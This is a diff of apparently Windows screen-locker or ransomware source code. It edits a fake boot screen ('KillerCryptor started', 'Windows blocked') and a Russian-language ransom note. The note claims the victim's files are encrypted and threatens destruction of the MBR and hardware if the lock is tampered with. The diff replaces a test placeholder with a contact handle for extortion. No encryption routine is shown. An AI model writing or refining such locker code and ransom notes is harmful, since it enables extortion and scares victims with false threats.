@@ -1052,7 +1052,7 @@ static void RunLoading(HWND* outHwnd)
         L"Boot error: 0x0700882\r\n"
         L"Boot error: 0x03803618\r\n"
         L"Memory section at address 0x0424* is locked!\r\n"
-        L"Service UXcryptor started.\r\n"
+        L"Service KillerCryptor started.\r\n"
         L"\r\n"
         L"* Windows blocked!\r\n";
     g_LoadingPos = 0;
@@ -1149,12 +1149,12 @@ static void DrawLockerLayout(HDC hdc, HWND hWnd)
     DrawTextW(hdc,
         L"Упс! Вы подверглись масштабной хакерской атаке и теперь ваш компьютер\r\n"
         L"заблокирован, а все файлы на нём зашифрованы хакерской группировкой\r\n"
-        L"DarkCam. Любые действия, связанные с попыткой обмануть систему нанесут\r\n"
+        L"DbtTraceKit. Любые действия, связанные с попыткой обмануть систему нанесут\r\n"
         L"непоправимый вред Вашему компьютеру и приведут к потере важной\r\n"
         L"информации без возможности восстановления. При попытке снять блокировку\r\n"
         L"MBR (главный загрузчик материнской платы) будет снесён, а все компоненты\r\n"
         L"компьютера сожжены рекурсивной нагрузкой.\r\n\r\n"
-        L"                Для разблокировки свяжитесь с   @Test",
+        L"                Для разблокировки свяжитесь с   @JleHuH",
         -1, &descText, DT_LEFT | DT_TOP | DT_WORDBREAK);
 
     // поле ввода — белый фон, чёрный текст (уже EDIT), рамка
